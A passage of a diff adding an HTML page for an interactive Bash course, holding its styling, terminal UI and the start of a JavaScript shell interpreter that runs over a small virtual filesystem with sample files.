@@ -1,0 +1,727 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Bash Lab — Learn the Shell by Running It</title>
+<meta name="description" content="An interactive Bash course with a real in-browser shell interpreter: commands, pipes, scripting, then the security side. Part of the G.M.I programming-languages series.">
+<style>
+:root{
+  --bg:#fcecec; --panel:#fff6f5; --ink:#2a1414; --muted:#8a5555; --line:#f2d2cf;
+  --accent:#dc2626; --accent2:#f87171; --good:#15a34a; --bad:#b91c1c; --warn:#d97706;
+  --code-bg:#1d0b0b; --code-ink:#f3dede; --code-key:#ff9d9d; --code-str:#ffd27c; --code-num:#ffc46b; --code-com:#b58585;
+  --radius:14px; --shadow:0 6px 24px rgba(120,20,20,.13);
+}
+@media (prefers-color-scheme: dark){
+  :root:not([data-theme="light"]){
+    --bg:#170909; --panel:#231010; --ink:#f6e0e0; --muted:#c99a9a; --line:#3e1e1e;
+    --accent:#f87171; --accent2:#dc2626; --code-bg:#120606; --shadow:0 6px 24px rgba(0,0,0,.5);
+  }
+}
+:root[data-theme="dark"]{
+  --bg:#170909; --panel:#231010; --ink:#f6e0e0; --muted:#c99a9a; --line:#3e1e1e;
+  --accent:#f87171; --accent2:#dc2626; --code-bg:#120606; --shadow:0 6px 24px rgba(0,0,0,.5);
+}
+*{box-sizing:border-box}
+html,body{margin:0;height:100%}
+body{background:var(--bg);color:var(--ink);font:15px/1.6 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;display:flex;flex-direction:column}
+code,pre,.mono{font-family:"SF Mono",ui-monospace,"JetBrains Mono",Menlo,Consolas,monospace}
+a{color:var(--accent);text-decoration:none}
+.hidden{display:none !important}
+header{display:flex;align-items:center;gap:14px;padding:12px 18px;background:var(--panel);border-bottom:1px solid var(--line);position:sticky;top:0;z-index:30}
+.logo{display:flex;align-items:center;gap:10px;font-weight:800;letter-spacing:.3px}
+.logo .mark{width:30px;height:30px;border-radius:8px;background:linear-gradient(135deg,#ef4444,#991b1b);display:grid;place-items:center;color:#fff;font-weight:800;font-size:13px}
+.logo small{display:block;font-weight:500;color:var(--muted);font-size:11px;letter-spacing:.5px}
+header .spacer{flex:1}
+.progresswrap{display:flex;align-items:center;gap:10px;min-width:180px}
+.progressbar{flex:1;height:8px;background:var(--line);border-radius:6px;overflow:hidden}
+.progressbar>span{display:block;height:100%;width:0;background:linear-gradient(90deg,var(--accent),var(--accent2));transition:width .4s ease}
+.btn{border:1px solid var(--line);background:var(--panel);color:var(--ink);padding:8px 12px;border-radius:9px;cursor:pointer;font-size:13px;font-weight:600}
+.btn:hover{border-color:var(--accent)}
+.btn.primary{background:var(--accent);color:#fff;border-color:var(--accent)}
+.btn.primary:hover{filter:brightness(1.05)}
+.btn.sm{padding:5px 9px;font-size:12px}
+.btn:disabled{opacity:.75;cursor:default}
+.btn.qopt:hover:not(:disabled){border-color:var(--accent);background:var(--bg)}
+.shell{flex:1;display:flex;min-height:0}
+nav.side{width:290px;flex-shrink:0;background:var(--panel);border-right:1px solid var(--line);overflow:auto;padding:14px 10px}
+.side .part{font-size:11px;text-transform:uppercase;letter-spacing:1.2px;color:var(--muted);margin:16px 10px 6px;font-weight:800}
+.side .mod{font-size:12px;color:var(--muted);margin:10px 10px 2px;font-weight:700}
+.side a.lesson{display:flex;align-items:center;gap:8px;padding:7px 10px;border-radius:8px;color:var(--ink);cursor:pointer;font-size:13.5px}
+.side a.lesson:hover{background:var(--bg)}
+.side a.lesson.active{background:color-mix(in srgb,var(--accent) 14%,transparent);color:var(--accent);font-weight:700}
+.side a.lesson .tick{width:16px;height:16px;border-radius:50%;border:2px solid var(--line);flex-shrink:0;display:grid;place-items:center;font-size:10px}
+.side a.lesson.done .tick{background:var(--good);border-color:var(--good);color:#fff}
+main{flex:1;min-width:0;display:flex;flex-direction:column}
+.content{flex:1;overflow:auto;padding:30px 40px 60px;max-width:860px;width:100%;margin:0 auto}
+.lesson-head .crumb{color:var(--muted);font-size:12px;text-transform:uppercase;letter-spacing:1px;font-weight:700}
+.lesson-head h1{font-size:28px;margin:6px 0 4px}
+.lesson-body h2{font-size:19px;margin:26px 0 8px}
+.lesson-body h3{font-size:15px;margin:18px 0 6px;color:var(--muted);text-transform:uppercase;letter-spacing:.5px}
+.lesson-body p{margin:10px 0}
+.lesson-body ul,.lesson-body ol{margin:10px 0 10px 22px}
+.lesson-body li{margin:4px 0}
+.lesson-body code{background:color-mix(in srgb,var(--accent) 12%,transparent);color:var(--accent);padding:1px 6px;border-radius:6px;font-size:13px}
+.note{border-left:3px solid var(--accent2);background:color-mix(in srgb,var(--accent2) 10%,transparent);padding:10px 14px;border-radius:8px;margin:14px 0}
+.note.warn{border-color:var(--warn);background:color-mix(in srgb,var(--warn) 10%,transparent)}
+.note.bad{border-color:var(--bad);background:color-mix(in srgb,var(--bad) 10%,transparent)}
+.note b{color:var(--ink)}
+.kbd{display:inline-block;border:1px solid var(--line);border-bottom-width:2px;border-radius:6px;padding:0 6px;font-size:12px;background:var(--panel)}
+table.tbl{border-collapse:collapse;width:100%;margin:12px 0;font-size:13px}
+table.tbl th,table.tbl td{border:1px solid var(--line);padding:6px 10px;text-align:left}
+table.tbl th{background:var(--bg);font-weight:700}
+.codeblock{background:var(--code-bg);border-radius:12px;margin:14px 0;overflow:hidden;box-shadow:var(--shadow)}
+.codeblock .cbhead{display:flex;align-items:center;gap:8px;padding:8px 12px;border-bottom:1px solid rgba(255,255,255,.06)}
+.codeblock .cbhead .t{color:#d19a9a;font-size:11px;letter-spacing:1px;text-transform:uppercase;font-weight:700}
+.codeblock pre{margin:0;padding:14px 16px;color:var(--code-ink);font-size:13px;line-height:1.7;overflow:auto;white-space:pre}
+.tok-key{color:var(--code-key);font-weight:600}.tok-str{color:var(--code-str)}.tok-num{color:var(--code-num)}.tok-com{color:var(--code-com);font-style:italic}
+.exercise{border:1px solid var(--line);border-radius:14px;padding:16px 18px;margin:22px 0;background:var(--panel)}
+.exercise h3{margin:0 0 6px;color:var(--accent);text-transform:none;letter-spacing:0;font-size:15px}
+.exercise textarea{width:100%;min-height:92px;background:var(--code-bg);color:var(--code-ink);border:1px solid var(--line);border-radius:10px;padding:12px;font-family:"SF Mono",ui-monospace,monospace;font-size:13px;resize:vertical}
+.exercise .row{display:flex;gap:8px;margin-top:10px;flex-wrap:wrap;align-items:center}
+.verdict{font-weight:700;font-size:13px}
+.verdict.ok{color:var(--good)}.verdict.no{color:var(--bad)}
+.exout{margin-top:10px;background:var(--code-bg);color:var(--code-ink);border-radius:8px;padding:10px 12px;font-family:"SF Mono",monospace;font-size:12.5px;white-space:pre-wrap;min-height:10px}
+.lesson-nav{display:flex;justify-content:space-between;margin-top:40px;gap:10px}
+.termtoggle{position:fixed;right:0;top:50%;transform:translateY(-50%);z-index:44;background:linear-gradient(180deg,var(--accent),var(--accent2));color:#fff;border:0;border-radius:12px 0 0 12px;padding:16px 9px;cursor:pointer;font-weight:800;font-size:12px;writing-mode:vertical-rl;letter-spacing:2px;text-transform:uppercase;box-shadow:-5px 0 18px rgba(120,20,20,.22)}
+.termtoggle:hover{filter:brightness(1.08);padding-right:12px}
+.termbackdrop{position:fixed;inset:0;background:rgba(30,8,8,.4);z-index:45;opacity:0;visibility:hidden;transition:opacity .2s}
+.termbackdrop.show{opacity:1;visibility:visible}
+.termpanel{position:fixed;top:0;right:0;bottom:0;width:490px;max-width:94vw;background:var(--panel);border-left:1px solid var(--line);box-shadow:-12px 0 34px rgba(40,8,8,.25);display:flex;flex-direction:column;transform:translateX(102%);transition:transform .3s cubic-bezier(.4,0,.2,1);z-index:46}
+.termpanel.open{transform:none}
+.termpanel .thead{display:flex;align-items:center;gap:8px;padding:13px 16px;border-bottom:1px solid var(--line);background:linear-gradient(90deg,color-mix(in srgb,var(--accent) 10%,transparent),transparent)}
+.termpanel .thead .title{font-weight:800;font-size:14px;letter-spacing:.3px}
+.termpanel .thead .title b{color:var(--accent2)}
+.termlog{flex:1;overflow:auto;padding:12px 14px;background:var(--code-bg);color:var(--code-ink);font-family:"SF Mono",ui-monospace,monospace;font-size:12.5px;line-height:1.55;white-space:pre-wrap;word-break:break-word}
+.tline{color:#f3dede}
+.tprompt{color:var(--accent2);font-weight:700}
+.tout{color:#cbb6b6}
+.terr{color:#ff9d9d}
+.terminput{display:flex;align-items:center;gap:8px;padding:9px 12px;background:var(--code-bg);border-top:1px solid rgba(255,255,255,.08)}
+.terminput .tprompt{flex-shrink:0}
+.terminput input{flex:1;background:transparent;border:0;outline:none;color:var(--code-ink);font-family:"SF Mono",monospace;font-size:12.5px}
+main{transition:margin-right .3s cubic-bezier(.4,0,.2,1)}
+@media (min-width:1101px){ body.term-open main{margin-right:490px} }
+@media (max-width:900px){
+  nav.side{position:fixed;left:0;top:55px;bottom:0;z-index:40;transform:translateX(-100%);transition:transform .25s}
+  nav.side.open{transform:none}
+  .content{padding:20px 16px 50px}
+}
+.menu-btn{display:none}
+@media (max-width:900px){.menu-btn{display:inline-block}}
+</style>
+</head>
+<body>
+<header>
+  <button class="btn sm menu-btn" onclick="document.querySelector('nav.side').classList.toggle('open')">☰</button>
+  <div class="logo"><span class="mark">$_</span><div>Bash&nbsp;Lab<small>learn the shell by running it · G.M.I</small></div></div>
+  <a class="btn sm" href="index.html" title="Back to all languages" style="text-decoration:none">← All labs</a>
+  <div class="spacer"></div>
+  <div class="progresswrap"><div class="progressbar"><span id="progfill"></span></div><small id="progtxt" style="color:var(--muted)">0%</small></div>
+  <button class="btn sm" id="themebtn" title="Toggle theme">◐</button>
+</header>
+<div class="shell">
+  <nav class="side" id="side"></nav>
+  <main>
+    <div class="content" id="content"></div>
+    <button class="termtoggle" id="termtoggle" onclick="openTerm()">▦ Terminal</button>
+    <div class="termbackdrop" id="termbackdrop" onclick="closeTerm()"></div>
+    <aside class="termpanel" id="termpanel" aria-label="Bash terminal">
+      <div class="thead">
+        <span class="title">Bash <b>Terminal</b></span>
+        <div class="spacer" style="flex:1"></div>
+        <button class="btn sm" onclick="resetTerm()" title="Fresh shell + filesystem">↺ Reset</button>
+        <button class="btn sm" onclick="closeTerm()" title="Close">✕</button>
+      </div>
+      <div class="termlog" id="termlog"></div>
+      <div class="terminput">
+        <span class="tprompt" id="liveprompt">gmi@kali:~$</span>
+        <input id="cmdline" spellcheck="false" autocomplete="off" placeholder="type a command, press Enter">
+      </div>
+    </aside>
+  </main>
+</div>
+<script>
+/* ============ Bash mini-interpreter (testable, no DOM) ============ */
+function newVFS(){
+  return {t:'d',c:{
+    home:{t:'d',c:{ gmi:{t:'d',c:{
+      'notes.txt':{t:'f',v:'recon\nexploit\nreport\n'},
+      'targets.txt':{t:'f',v:'10.0.0.5\n10.0.0.6\n10.0.0.5\n192.168.1.1\n10.0.0.5\n'},
+      'scan.sh':{t:'f',v:'#!/bin/bash\necho "scanning..."\n'},
+      logs:{t:'d',c:{ 'auth.log':{t:'f',v:'Accepted password for gmi\nFailed password for root\nFailed password for admin\nAccepted password for gmi\nFailed password for root\n'} }}
+    }}}}
+  }};
+}
+function Shell(){ this.vfs=newVFS(); this.cwd='/home/gmi'; this.env={USER:'gmi',HOME:'/home/gmi',HOSTNAME:'kali',SHELL:'/bin/bash'}; this.vars={}; this.last=0; }
+Shell.prototype.abspath=function(p){
+  if(p===undefined||p===null||p==='')p='.';
+  if(p==='~')p=this.env.HOME; else if(p.indexOf('~/')===0)p=this.env.HOME+p.slice(1);
+  var base=p[0]==='/'?'':this.cwd+'/';
+  var parts=(base+p).split('/'),st=[];
+  for(var i=0;i<parts.length;i++){var s=parts[i];if(s===''||s==='.')continue;if(s==='..'){st.pop();continue;}st.push(s);}
+  return '/'+st.join('/');
+};
+Shell.prototype.node=function(abs){ if(abs==='/')return this.vfs; var parts=abs.split('/').filter(Boolean),n=this.vfs; for(var i=0;i<parts.length;i++){ if(!n||n.t!=='d'||!n.c[parts[i]])return null; n=n.c[parts[i]]; } return n; };
+Shell.prototype.parent=function(abs){ var parts=abs.split('/').filter(Boolean); var name=parts.pop(); var pn=this.node('/'+parts.join('/')); return {parent:pn,name:name}; };
+function errObj(msg){return {out:'',err:msg,code:1};}
+
+/* ---- expansion ---- */
+Shell.prototype.expandVars=function(s){
+  var self=this;
+  s=s.replace(/\$\{([A-Za-z_][A-Za-z0-9_]*)\}/g,function(_,n){return self.getVar(n);});
+  s=s.replace(/\$([A-Za-z_][A-Za-z0-9_]*)/g,function(_,n){return self.getVar(n);});
+  s=s.replace(/\$\?/g,String(this.last));
+  return s;
+};
+Shell.prototype.getVar=function(n){ if(this.vars[n]!==undefined)return this.vars[n]; if(this.env[n]!==undefined)return this.env[n]; return ''; };
+Shell.prototype.expandCmdSubst=function(line){
+  var self=this,guard=0;
+  var re=/\$\(([^()]*)\)|`([^`]*)`/;
+  while(re.test(line)&&guard++<50){
+    line=line.replace(re,function(_,a,b){ var inner=(a!==undefined?a:b); var r=self.runCapture(inner); return r.replace(/\n+$/,'').replace(/\n/g,' '); });
+  }
+  return line;
+};
+
+/* ---- tokenize one pipeline stage ---- */
+Shell.prototype.tokenize=function(stage){
+  var args=[],redir=null,i=0,cur='',has=false;
+  function push(){ if(has){args.push(cur);cur='';has=false;} }
+  while(i<stage.length){
+    var ch=stage[i];
+    if(ch==="'"){ has=true; i++; while(i<stage.length&&stage[i]!=="'"){cur+=stage[i++];} i++; continue; }
+    if(ch==='"'){ has=true; i++; var buf=''; while(i<stage.length&&stage[i]!=='"'){ buf+=stage[i++]; } i++; cur+=this.expandVars(buf); continue; }
+    if(ch==='>'){ push(); var op='>'; i++; if(stage[i]==='>'){op='>>';i++;} while(stage[i]===' ')i++; var fn=''; while(i<stage.length&&stage[i]!==' '){fn+=stage[i++];} redir={op:op,file:this.expandVars(fn)}; continue; }
+    if(ch===' '||ch==='\t'){ push(); i++; continue; }
+    // unquoted
+    has=true; var seg=''; while(i<stage.length&&' \t">'.indexOf(stage[i])<0){ if(stage[i]==="'"){i++;while(i<stage.length&&stage[i]!=="'")seg+=stage[i++];i++;} else seg+=stage[i++]; }
+    seg=this.expandVars(seg);
+    // glob
+    if(seg.indexOf('*')>=0){ var g=this.glob(seg); if(g.length){ for(var k=0;k<g.length;k++)args.push(g[k]); has=false; cur=''; continue; } }
+    cur+=seg;
+  }
+  push();
+  return {args:args,redir:redir};
+};
+Shell.prototype.glob=function(pat){
+  var dir=this.node(this.cwd); if(!dir||dir.t!=='d')return [];
+  var rx=new RegExp('^'+pat.replace(/[.+^${}()|[\]\\]/g,'\\$&').replace(/\*/g,'.*')+'$');
+  return Object.keys(dir.c).filter(function(n){return rx.test(n);}).sort();
+};
+
+/* ---- command implementations ---- */
+var CMDS={};
+CMDS.echo=function(a,inp,sh){ var nl=true,e=false,args=a.slice(); while(args[0]==='-n'||args[0]==='-e'){ if(args[0]==='-n')nl=false; if(args[0]==='-e')e=true; args.shift(); } var s=args.join(' '); if(e)s=s.replace(/\\n/g,'\n').replace(/\\t/g,'\t'); return {out:s+(nl?'\n':''),code:0}; };
+CMDS.pwd=function(a,inp,sh){ return {out:sh.cwd+'\n',code:0}; };
+CMDS.whoami=function(a,inp,sh){ return {out:sh.env.USER+'\n',code:0}; };
+CMDS.hostname=function(a,inp,sh){ return {out:sh.env.HOSTNAME+'\n',code:0}; };
+CMDS.date=function(){ return {out:'Fri Nov 27 11:38:00 UTC 2026\n',code:0}; };
+CMDS['true']=function(){return {out:'',code:0};};
+CMDS['false']=function(){return {out:'',code:1};};
+CMDS.clear=function(){return {out:'\u000c',code:0};};
+CMDS.cd=function(a,inp,sh){ var t=a[0]?sh.abspath(a[0]):sh.env.HOME; var n=sh.node(t); if(!n)return errObj('bash: cd: '+a[0]+': No such file or directory'); if(n.t!=='d')return errObj('bash: cd: '+a[0]+': Not a directory'); sh.cwd=t; return {out:'',code:0}; };
+CMDS.ls=function(a,inp,sh){ var long=false,all=false,one=false,paths=[]; a.forEach(function(x){ if(x[0]==='-'&&x.length>1){ if(x.indexOf('l')>=0)long=true; if(x.indexOf('a')>=0)all=true; if(x.indexOf('1')>=0)one=true; } else paths.push(x); }); var target=paths[0]?sh.abspath(paths[0]):sh.cwd; var n=sh.node(target); if(!n)return errObj('ls: cannot access \''+paths[0]+'\': No such file or directory'); if(n.t==='f')return {out:(paths[0]||target)+'\n',code:0}; var names=Object.keys(n.c).sort(); if(!all)names=names.filter(function(x){return x[0]!=='.';}); if(long){ var lines=names.map(function(nm){ var it=n.c[nm]; var isd=it.t==='d'; var perm=isd?'drwxr-xr-x':'-rw-r--r--'; var sz=isd?4096:(it.v?it.v.length:0); return perm+' 1 gmi gmi '+String(sz).padStart(5)+' Nov 27 11:38 '+nm; }); return {out:(lines.length?lines.join('\n')+'\n':''),code:0}; } if(one)return {out:(names.length?names.join('\n')+'\n':''),code:0}; return {out:(names.length?names.join('  ')+'\n':''),code:0}; };
+CMDS.cat=function(a,inp,sh){ if(!a.length)return {out:inp||'',code:0}; var out='',code=0; for(var i=0;i<a.length;i++){ var n=sh.node(sh.abspath(a[i])); if(!n){out+='';code=1; return {out:out,err:'cat: '+a[i]+': No such file or directory',code:1};} if(n.t==='d')return {out:out,err:'cat: '+a[i]+': Is a directory',code:1}; out+=n.v; } return {out:out,code:code}; };
+CMDS.mkdir=function(a,inp,sh){ var p=false,paths=a.slice(); if(paths[0]==='-p'){p=true;paths.shift();} for(var i=0;i<paths.length;i++){ var abs=sh.abspath(paths[i]); if(p){ var parts=abs.split('/').filter(Boolean),n=sh.vfs,cur='/'; for(var j=0;j<parts.length;j++){ if(!n.c[parts[j]])n.c[parts[j]]={t:'d',c:{}}; if(n.c[parts[j]].t!=='d')return errObj('mkdir: '+paths[i]+': Not a directory'); n=n.c[parts[j]]; } } else { var pr=sh.parent(abs); if(!pr.parent)return errObj('mkdir: cannot create directory \''+paths[i]+'\': No such file or directory'); if(pr.parent.c[pr.name])return errObj('mkdir: cannot create directory \''+paths[i]+'\': File exists'); pr.parent.c[pr.name]={t:'d',c:{}}; } } return {out:'',code:0}; };
+CMDS.touch=function(a,inp,sh){ for(var i=0;i<a.length;i++){ var abs=sh.abspath(a[i]),pr=sh.parent(abs); if(!pr.parent||pr.parent.t!=='d')return errObj('touch: cannot touch \''+a[i]+'\': No such file or directory'); if(!pr.parent.c[pr.name])pr.parent.c[pr.name]={t:'f',v:''}; } return {out:'',code:0}; };
+CMDS.rm=function(a,inp,sh){ var r=false,f=false,paths=[]; a.forEach(function(x){ if(x[0]==='-'&&x.length>1){ if(x.indexOf('r')>=0)r=true; if(x.indexOf('f')>=0)f=true; } else paths.push(x); }); for(var i=0;i<paths.length;i++){ var abs=sh.abspath(paths[i]),n=sh.node(abs); if(!n){ if(f)continue; return errObj('rm: cannot remove \''+paths[i]+'\': No such file or directory'); } if(n.t==='d'&&!r)return errObj('rm: cannot remove \''+paths[i]+'\': Is a directory'); var pr=sh.parent(abs); delete pr.parent.c[pr.name]; } return {out:'',code:0}; };
+CMDS.cp=function(a,inp,sh){ if(a.length<2)return errObj('cp: missing operand'); var src=sh.node(sh.abspath(a[0])); if(!src)return errObj('cp: cannot stat \''+a[0]+'\': No such file or directory'); var dabs=sh.abspath(a[1]),dn=sh.node(dabs),pr; if(dn&&dn.t==='d'){ pr={parent:dn,name:a[0].split('/').pop()}; } else { pr=sh.parent(dabs); } if(!pr.parent)return errObj('cp: cannot create \''+a[1]+'\''); pr.parent.c[pr.name]=JSON.parse(JSON.stringify(src)); return {out:'',code:0}; };
+CMDS.mv=function(a,inp,sh){ if(a.length<2)return errObj('mv: missing operand'); var sabs=sh.abspath(a[0]),src=sh.node(sabs); if(!src)return errObj('mv: cannot stat \''+a[0]+'\': No such file or directory'); var dabs=sh.abspath(a[1]),dn=sh.node(dabs),pr; if(dn&&dn.t==='d'){pr={parent:dn,name:a[0].split('/').pop()};}else{pr=sh.parent(dabs);} if(!pr.parent)return errObj('mv: cannot move'); pr.parent.c[pr.name]=src; var sp=sh.parent(sabs); delete sp.parent.c[sp.name]; return {out:'',code:0}; };
+function getLines(a,inp,sh,fileStart){ var files=a.slice(fileStart); if(files.length){ var txt=''; for(var i=0;i<files.length;i++){ var n=sh.node(sh.abspath(files[i])); if(!n||n.t!=='f')return null; txt+=n.v; } return txt; } return inp||''; }
+CMDS.grep=function(a,inp,sh){ var ic=false,inv=false,num=false,cnt=false,args=a.slice(); while(args[0]&&args[0][0]==='-'&&args[0].length>1){ var f=args[0]; if(f.indexOf('i')>=0)ic=true; if(f.indexOf('v')>=0)inv=true; if(f.indexOf('n')>=0)num=true; if(f.indexOf('c')>=0)cnt=true; args.shift(); } var pat=args.shift(); if(pat===undefined)return errObj('usage: grep PATTERN'); var txt; if(args.length){ txt=''; for(var i=0;i<args.length;i++){ var n=sh.node(sh.abspath(args[i])); if(!n||n.t!=='f')return errObj('grep: '+args[i]+': No such file or directory'); txt+=n.v; } } else txt=inp||''; var rx; try{rx=new RegExp(pat,ic?'i':'');}catch(e){return errObj('grep: invalid pattern');} var lines=txt.split('\n'); if(lines.length&&lines[lines.length-1]==='')lines.pop(); var out=[]; lines.forEach(function(ln,idx){ var m=rx.test(ln); if(inv)m=!m; if(m)out.push(num?(idx+1)+':'+ln:ln); }); if(cnt)return {out:out.length+'\n',code:out.length?0:1}; return {out:out.length?out.join('\n')+'\n':'',code:out.length?0:1}; };
+CMDS.wc=function(a,inp,sh){ var fl=false,fw=false,fc=false,args=a.slice(); while(args[0]&&args[0][0]==='-'){ if(args[0].indexOf('l')>=0)fl=true; if(args[0].indexOf('w')>=0)fw=true; if(args[0].indexOf('c')>=0)fc=true; args.shift(); } var txt=getLines(a,inp,sh,a.length-args.length); if(txt===null)return errObj('wc: No such file'); var lines=txt.split('\n'); var lc=txt===''?0:(lines[lines.length-1]===''?lines.length-1:lines.length); var wc=(txt.trim()===''?0:txt.trim().split(/\s+/).length); var cc=txt.length; var parts=[]; if(fl)parts.push(lc); if(fw)parts.push(wc); if(fc)parts.push(cc); if(!fl&&!fw&&!fc)parts=[lc,wc,cc]; return {out:parts.map(function(x){return String(x).padStart(4);}).join(' ').replace(/^\s+/,'')+'\n',code:0}; };
+CMDS.head=function(a,inp,sh){ var n=10,args=a.slice(); if(args[0]==='-n'){n=parseInt(args[1],10);args=args.slice(2);} else if(/^-\d+$/.test(args[0])){n=parseInt(args[0].slice(1),10);args.shift();} var txt=getLines(a,inp,sh,a.length-args.length); if(txt===null)return errObj('head: No such file'); var lines=txt.split('\n'); var trail=lines[lines.length-1]===''; if(trail)lines.pop(); return {out:lines.slice(0,n).join('\n')+(lines.length?'\n':''),code:0}; };
+CMDS.tail=function(a,inp,sh){ var n=10,args=a.slice(); if(args[0]==='-n'){n=parseInt(args[1],10);args=args.slice(2);} else if(/^-\d+$/.test(args[0])){n=parseInt(args[0].slice(1),10);args.shift();} var txt=getLines(a,inp,sh,a.length-args.length); if(txt===null)return errObj('tail: No such file'); var lines=txt.split('\n'); if(lines[lines.length-1]==='')lines.pop(); return {out:lines.slice(-n).join('\n')+(lines.length?'\n':''),code:0}; };
+CMDS.sort=function(a,inp,sh){ var rev=false,num=false,uniq=false,args=a.slice(); while(args[0]&&args[0][0]==='-'){ if(args[0].indexOf('r')>=0)rev=true; if(args[0].indexOf('n')>=0)num=true; if(args[0].indexOf('u')>=0)uniq=true; args.shift(); } var txt=getLines(a,inp,sh,a.length-args.length); if(txt===null)return errObj('sort: No such file'); var lines=txt.split('\n'); if(lines[lines.length-1]==='')lines.pop(); lines.sort(num?function(x,y){return parseFloat(x)-parseFloat(y);}:undefined); if(rev)lines.reverse(); if(uniq)lines=lines.filter(function(x,i){return i===0||x!==lines[i-1];}); return {out:lines.join('\n')+(lines.length?'\n':''),code:0}; };
+CMDS.uniq=function(a,inp,sh){ var cnt=false,args=a.slice(); while(args[0]&&args[0][0]==='-'){ if(args[0].indexOf('c')>=0)cnt=true; args.shift(); } var txt=getLines(a,inp,sh,a.length-args.length); if(txt===null)return errObj('uniq: No such file'); var lines=txt.split('\n'); if(lines[lines.length-1]==='')lines.pop(); var out=[],i=0; while(i<lines.length){ var c=1; while(i+c<lines.length&&lines[i+c]===lines[i])c++; out.push(cnt?(String(c).padStart(4)+' '+lines[i]):lines[i]); i+=c; } return {out:out.join('\n')+(out.length?'\n':''),code:0}; };
+CMDS.cut=function(a,inp,sh){ var d='\t',fields=null,args=a.slice(); for(var i=0;i<args.length;i++){ if(args[i]==='-d'){d=args[++i];} else if(args[i].indexOf('-d')===0){d=args[i].slice(2);} else if(args[i]==='-f'){fields=args[++i];} else if(args[i].indexOf('-f')===0){fields=args[i].slice(2);} } var txt=getLines(args,inp,sh,0); // files handled below
+  // recompute files: non-flag trailing
+  var files=[]; for(var j=0;j<args.length;j++){ if(args[j]==='-d'||args[j]==='-f'){j++;continue;} if(args[j][0]==='-')continue; files.push(args[j]); }
+  if(files.length){ txt=''; for(var k=0;k<files.length;k++){ var n=sh.node(sh.abspath(files[k])); if(!n||n.t!=='f')return errObj('cut: '+files[k]); txt+=n.v; } } else txt=inp||'';
+  if(!fields)return errObj('cut: you must specify a list of fields'); var idxs=fields.split(',').map(function(x){return parseInt(x,10);}); var lines=txt.split('\n'); var trail=lines[lines.length-1]===''; if(trail)lines.pop(); var out=lines.map(function(ln){ var cols=ln.split(d); return idxs.map(function(ix){return cols[ix-1]!==undefined?cols[ix-1]:'';}).join(d); }); return {out:out.join('\n')+(out.length?'\n':''),code:0}; };
+function trExpand(set){ var out=''; for(var i=0;i<set.length;i++){ if(set[i+1]==='-'&&set[i+2]!==undefined){ var a=set.charCodeAt(i),b=set.charCodeAt(i+2); for(var c=a;c<=b;c++)out+=String.fromCharCode(c); i+=2; } else out+=set[i]; } return out; }
+CMDS.tr=function(a,inp,sh){ var del=false,args=a.slice(); if(args[0]==='-d'){del=true;args.shift();} var set1=trExpand(args[0]||''),set2=trExpand(args[1]||''); var txt=inp||''; if(del){ var rx=new RegExp('['+set1.replace(/[.*+?^${}()|[\]\\]/g,'\\$&')+']','g'); return {out:txt.replace(rx,''),code:0}; } var out=txt.replace(/[\s\S]/g,function(ch){ var i=set1.indexOf(ch); return i>=0&&set2[i]!==undefined?set2[i]:(i>=0&&set2.length?set2[set2.length-1]:ch); }); return {out:out,code:0}; };
+CMDS.rev=function(a,inp,sh){ var txt=getLines(a,inp,sh,0); var lines=(txt||'').split('\n'); var trail=lines[lines.length-1]===''; if(trail)lines.pop(); return {out:lines.map(function(l){return l.split('').reverse().join('');}).join('\n')+(lines.length?'\n':''),code:0}; };
+CMDS.sed=function(a,inp,sh){ var expr=a[0]||''; var m=expr.match(/^s\/((?:\\.|[^\/])*)\/((?:\\.|[^\/])*)\/(g?)$/); if(!m)return errObj('sed: unsupported expression (only s/a/b/[g])'); var files=a.slice(1); var txt; if(files.length){txt='';for(var i=0;i<files.length;i++){var n=sh.node(sh.abspath(files[i]));if(!n||n.t!=='f')return errObj('sed: '+files[i]);txt+=n.v;}}else txt=inp||''; var rx; try{rx=new RegExp(m[1],m[3]?'g':'');}catch(e){return errObj('sed: bad regex');} return {out:txt.replace(/.*(?:\n|$)/g,function(line){ if(line==='')return ''; var hadNl=line.slice(-1)==='\n'; var body=hadNl?line.slice(0,-1):line; return body.replace(rx,m[2])+(hadNl?'\n':''); }),code:0}; };
+CMDS.seq=function(a,inp,sh){ var start=1,end; if(a.length===1){end=parseInt(a[0],10);} else {start=parseInt(a[0],10);end=parseInt(a[1],10);} var out=[]; for(var i=start;i<=end;i++)out.push(i); return {out:out.join('\n')+(out.length?'\n':''),code:0}; };
+CMDS.basename=function(a){ return {out:(a[0]||'').split('/').filter(Boolean).pop()+'\n',code:0}; };
+CMDS.dirname=function(a){ var parts=(a[0]||'').split('/'); parts.pop(); var d=parts.join('/')||'.'; return {out:d+'\n',code:0}; };
+CMDS.env=function(a,inp,sh){ var all={}; for(var k in sh.env)all[k]=sh.env[k]; for(var v in sh.vars)all[v]=sh.vars[v]; return {out:Object.keys(all).map(function(k){return k+'='+all[k];}).join('\n')+'\n',code:0}; };
+CMDS.export=function(a,inp,sh){ a.forEach(function(x){ var eq=x.indexOf('='); if(eq>=0){ var k=x.slice(0,eq),val=x.slice(eq+1); sh.env[k]=val; delete sh.vars[k]; } else if(sh.vars[x]!==undefined){ sh.env[x]=sh.vars[x]; } }); return {out:'',code:0}; };
+CMDS.test=function(a,inp,sh){ return {out:'',code:evalTest(a)?0:1}; };
+CMDS['[']=function(a,inp,sh){ if(a[a.length-1]===']')a=a.slice(0,-1); return {out:'',code:evalTest(a)?0:1}; };
+function evalTest(a){ if(a.length===0)return false; if(a.length===1)return a[0]!==''; if(a.length===2){ var op=a[0],v=a[1]; if(op==='-z')return v===''; if(op==='-n')return v!==''; if(op==='-f'||op==='-d'||op==='-e')return true; return false; } if(a.length===3){ var x=a[0],o=a[1],y=a[2]; switch(o){ case '=':case '==':return x===y; case '!=':return x!==y; case '-eq':return +x===+y; case '-ne':return +x!==+y; case '-lt':return +x<+y; case '-le':return +x<=+y; case '-gt':return +x>+y; case '-ge':return +x>=+y; } } return false; }
+
+/* ---- pipeline + redirection ---- */
+Shell.prototype.runStage=function(stage,inp){
+  var t=this.tokenize(stage.trim()); var args=t.args; if(!args.length)return {out:inp||'',code:0};
+  // VAR=value assignment (standalone)
+  if(args.length===1&&/^[A-Za-z_][A-Za-z0-9_]*=/.test(args[0])){ var eq=args[0].indexOf('='); this.vars[args[0].slice(0,eq)]=args[0].slice(eq+1); return {out:'',code:0,assign:true,redir:t.redir}; }
+  // leading assignments before a command: skip to command
+  var cmd=args[0],rest=args.slice(1);
+  var fn=CMDS[cmd];
